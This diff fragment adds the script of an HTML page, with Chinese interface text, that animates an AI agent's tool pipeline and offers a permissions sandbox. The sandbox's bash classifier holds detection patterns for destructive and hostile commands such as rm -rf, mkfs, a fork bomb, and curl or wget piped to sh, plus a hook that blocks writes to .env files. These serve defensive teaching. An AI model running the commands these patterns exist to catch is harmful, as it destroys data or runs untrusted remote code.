+        btn.className = `panel-tab px-3 py-1.5 rounded-lg text-xs font-semibold cursor-pointer transition ${
+          active
+            ? 'bg-[var(--primary)] text-[var(--primary-foreground)]'
+            : 'bg-[var(--content)] text-[var(--muted-foreground)] hover:text-[var(--foreground)]'
+        }`;
+      });
+      ['code', 'state', 'sandbox'].forEach((id) => {
+        document.getElementById('tab-' + id).classList.toggle('hidden', id !== currentTab);
+      });
+    }
+
+    function renderAll() {
+      document.getElementById('phaseBadge').textContent = `Step ${currentStageIdx + 1} / ${STAGES.length}`;
+      renderScenarioBar();
+      renderTimelineBar();
+      renderSvgState();
+      renderNarrative();
+      renderCodePanel();
+      renderStateInspector();
+      renderAtlas();
+      renderTabs();
+    }
+
+    // =========================================================================
+    // 6. Interactive Permissions & Hooks Sandbox (Exact Code Logic Replica)
+    // =========================================================================
+    const TOOL_ACCESS = {
+      owner: { allow: '*', deny: [] },
+      collaborator: { allow: '*', deny: ['bash'] },
+      guest: { allow: ['get_weather', 'calculator', 'read_file', 'list_directory', 'glob', 'grep', 'rag_search'], deny: [] }
+    };
+    const DANGEROUS_PATTERNS = [
+      { pattern: /\brm\s+(-[a-zA-Z]*f[a-zA-Z]*\s+|.*-rf\b|.*--force)/, reason: '强制删除文件' },
+      { pattern: /\brm\s+-[a-zA-Z]*r/, reason: '递归删除' },
+      { pattern: /\bsudo\b/, reason: '提权操作' },
+      { pattern: /\bmkfs\b/, reason: '格式化磁盘' },
+      { pattern: /\bdd\s+.*of=\/dev\//, reason: '直接写设备' },
+      { pattern: /:\(\)\s*\{.*\|.*&\s*\}/, reason: 'Fork bomb' },
+      { pattern: />\s*\/dev\/sd[a-z]/, reason: '覆写磁盘设备' },
+      { pattern: /\bchmod\s+777\b/, reason: '开放所有权限' },
+      { pattern: /\bcurl\b.*\|\s*(ba)?sh/, reason: '远程脚本执行' },
+      { pattern: /\bwget\b.*\|\s*(ba)?sh/, reason: '远程脚本执行' },
+      { pattern: /\beval\b/, reason: 'eval 动态执行' },
+      { pattern: />\s*\/etc\//, reason: '覆写系统配置' }
+    ];
+    const MODERATE_PATTERNS = [
+      { pattern: /\brm\b/, reason: '删除文件' },
+      { pattern: /\bmv\b/, reason: '移动/重命名文件' },
+      { pattern: /\bchmod\b/, reason: '修改权限' },
+      { pattern: /\bchown\b/, reason: '修改所有者' },
+      { pattern: /\bkill\b/, reason: '终止进程' },
+      { pattern: /\bpkill\b/, reason: '批量终止进程' },
+      { pattern: /\bgit\s+push\b/, reason: 'Git 推送' },
+      { pattern: /\bgit\s+reset\s+--hard\b/, reason: 'Git 硬重置' },
+      { pattern: /\bnpm\s+publish\b/, reason: '发布 npm 包' },
+      { pattern: /\bdocker\s+rm\b/, reason: '删除容器' }
+    ];
+
+    function runSandbox() {
+      const role = document.getElementById('sbRole').value;
+      const tool = document.getElementById('sbTool').value;
+      const rawInput = document.getElementById('sbInput').value.trim();
+      const enableEnvBlock = document.getElementById('sbBlockHook').checked;
+
+      const steps = [];
+      // 1. Role Check (getActiveTools)
+      const access = TOOL_ACCESS[role];
+      const allowedByRole = !access.deny.includes(tool) && (access.allow === '*' || access.allow.includes(tool));
+      if (!allowedByRole) {
+        steps.push({ status: 'error', title: '关卡 0：角色权限过滤 (canUseTool)', detail: `角色 "${role}" 无权使用 "${tool}"，该工具在 toAISDKFormat() 时已被隐藏，模型根本无法调用！` });
+        renderSandboxResult(steps);
+        return;
+      }
+      steps.push({ status: 'ok', title: '关卡 0：角色权限过滤 (canUseTool)', detail: `角色 "${role}" 允许调用 "${tool}" ✓` });
+
+      // 2. Bash Classifier
+      if (tool === 'bash') {
+        let level = 'safe';
+        let reason = '';
+        for (const p of DANGEROUS_PATTERNS) {
+          if (p.pattern.test(rawInput)) { level = 'dangerous'; reason = p.reason; break; }
+        }
+        if (level === 'safe') {
+          for (const p of MODERATE_PATTERNS) {
+            if (p.pattern.test(rawInput)) { level = 'moderate'; reason = p.reason; break; }
+          }
+        }
+        if (level === 'dangerous') {
+          steps.push({ status: 'error', title: '关卡 1：Bash 风险分类器', detail: `[拒绝执行] 命中高危规则（${reason}），命令 "${rawInput}" 被立即阻断！` });
+          renderSandboxResult(steps);
+          return;
+        } else if (level === 'moderate') {
+          steps.push({ status: 'warn', title: '关卡 1：Bash 风险分类器', detail: `[安全] ⚠ 命中中危规则（${reason}），打印终端告警后放行` });
+        } else {
+          steps.push({ status: 'ok', title: '关卡 1：Bash 风险分类器', detail: `判定为 safe，直接放行 ✓` });
+        }
+      } else {
+        steps.push({ status: 'ok', title: '关卡 1：Bash 风险分类器', detail: `非 bash 工具，自动跳过 ✓` });
+      }
+
+      // 3. Pre-Tool Hooks
+      if (tool === 'write_file' && enableEnvBlock && rawInput.includes('.env')) {
+        steps.push({ status: 'error', title: '关卡 2：Pre-Tool Hooks (runPre)', detail: `[Hook 拦截] 自定义 protect-env Hook 阻止写入敏感文件 "${rawInput}"！` });
+        renderSandboxResult(steps);
+        return;
+      }
+      if (tool === 'write_file') {
+        steps.push({ status: 'warn', title: '关卡 2：Pre-Tool Hooks (runPre)', detail: `[audit] 记录审计日志：write_file → ${rawInput || 'unknown'}，返回 action: "allow"` });
+      } else {
+        steps.push({ status: 'ok', title: '关卡 2：Pre-Tool Hooks (runPre)', detail: `audit-log 放行 (action: "allow") ✓` });
+      }
+
+      // 4. RW Lock + Execute
+      const isSafe = ['read_file', 'rag_search', 'mcp__github__list_issues'].includes(tool);
+      steps.push({
+        status: 'ok',
+        title: '关卡 3：并发读写锁 + Execute + 60/40 截断',
+        detail: isSafe
+          ? 'isConcurrencySafe=true → 获取共享锁 acquireConcurrent()（可与其他只读工具并行执行）'
+          : 'isConcurrencySafe=false → 获取独占锁 acquireExclusive()（等待所有共享锁释放后串行执行）'
+      });
+
+      // 5. Post-Tool Hooks + Release
+      if (tool === 'bash') {
+        const ts = new Date().toISOString();
+        steps.push({
+          status: 'warn',
+          title: '关卡 4：Post-Tool Hooks + finally 释放锁',
+          detail: `bash-timestamp 改写输出 → "[${ts}]\\n(command output)"，并在 finally 释放独占锁唤醒 waitQueue`
+        });
+      } else {
+        steps.push({
+          status: 'ok',
+          title: '关卡 4：Post-Tool Hooks + finally 释放锁',
+          detail: `无输出改写，返回截断后的结果并在 finally 释放锁 ✓`
+        });
+      }
+
+      renderSandboxResult(steps);
+    }
+
+    function renderSandboxResult(steps) {
+      const box = document.getElementById('sbResult');
+      box.innerHTML = steps.map((s) => {
+        const color = s.status === 'error'
+          ? 'border-[var(--error)] text-[var(--error)]'
+          : s.status === 'warn'
+            ? 'border-[var(--warning)] text-[var(--warning)]'
+            : 'border-[var(--success)] text-[var(--success)]';
+        const icon = s.status === 'error' ? '✖' : s.status === 'warn' ? '⚠' : '✔';
+        return `<div class="p-2.5 rounded-lg border-l-4 ${color} bg-[var(--content)] space-y-0.5 step-fade">
+          <div class="text-xs font-bold">${icon} ${s.title}</div>
+          <div class="text-xs text-[var(--foreground)] font-mono">${escapeHtml(s.detail)}</div>
+        </div>`;
+      }).join('');
+    }
+
+    // =========================================================================
+    // 7. Navigation, Playback & Event Wiring
+    // =========================================================================
+    function goToStage(idx) {
+      currentStageIdx = (idx + STAGES.length) % STAGES.length;
+      currentFileIdx = 0;
+      renderAll();
+    }
+
+    function stopPlay() {
+      isPlaying = false;
+      if (playTimer) clearInterval(playTimer);
+      playTimer = null;
+      document.getElementById('btnPlay').textContent = '▶ 自动播放';
+    }
+
+    function startPlay() {
+      stopPlay();
+      isPlaying = true;
+      document.getElementById('btnPlay').textContent = '⏸ 暂停播放';
+      const ms = Number(document.getElementById('speedSelect').value) || 2800;
+      playTimer = setInterval(() => {
+        goToStage(currentStageIdx + 1);
+      }, ms);
+    }
+
+    document.getElementById('btnPlay').addEventListener('click', () => {
+      if (isPlaying) stopPlay();
+      else startPlay();
+    });
+    document.getElementById('btnPrev').addEventListener('click', () => {
+      stopPlay();
+      goToStage(currentStageIdx - 1);
+    });
+    document.getElementById('btnNext').addEventListener('click', () => {
+      stopPlay();
+      goToStage(currentStageIdx + 1);
+    });
+    document.getElementById('btnReset').addEventListener('click', () => {
+      stopPlay();
+      goToStage(0);
+    });
+    document.getElementById('speedSelect').addEventListener('change', () => {
+      if (isPlaying) startPlay();
+    });
+
+    // SVG Node Click -> Jump to stage
+    document.querySelectorAll('.node-group').forEach((g) => {
+      g.addEventListener('click', () => {
+        stopPlay();
+        goToStage(Number(g.dataset.stage));
+      });
+    });
+
+    // Right Panel Tabs
+    document.querySelectorAll('.panel-tab').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        currentTab = btn.dataset.tab;
+        renderTabs();
+        if (currentTab === 'sandbox') runSandbox();
+      });
+    });
+
+    // Sandbox controls
+    document.getElementById('sbRun').addEventListener('click', runSandbox);
+    document.getElementById('sbTool').addEventListener('change', (e) => {
+      const val = e.target.value;
+      const input = document.getElementById('sbInput');
+      if (val === 'write_file') input.value = '.env';
+      else if (val === 'bash') input.value = 'echo hello world';
+      else input.value = 'src/index.ts';
+      runSandbox();
+    });
+    document.getElementById('sbRole').addEventListener('change', runSandbox);
+    document.querySelectorAll('.sb-preset').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        document.getElementById('sbTool').value = 'bash';
+        document.getElementById('sbInput').value = btn.dataset.preset;
+        runSandbox();
+      });
+    });
+
+    // Keyboard shortcuts
+    document.addEventListener('keydown', (e) => {
+      if (e.target.tagName === 'INPUT' || e.target.tagName === 'SELECT' || e.target.tagName === 'TEXTAREA') return;
+      if (e.code === 'Space') {
+        e.preventDefault();
+        if (isPlaying) stopPlay(); else startPlay();
+      } else if (e.key === 'ArrowRight') {
+        stopPlay(); goToStage(currentStageIdx + 1);
+      } else if (e.key === 'ArrowLeft') {
+        stopPlay(); goToStage(currentStageIdx - 1);
+      } else if (e.key >= '1' && e.key <= '8') {
+        stopPlay(); goToStage(Number(e.key) - 1);
+      }
+    });
+
+    // Theme sync listener
+    window.addEventListener('themechange', () => {
+      renderSvgState();
+    });
+
+    // Initial render
+    renderAll();
+    runSandbox();
+  </script>
+</body>
+</html>
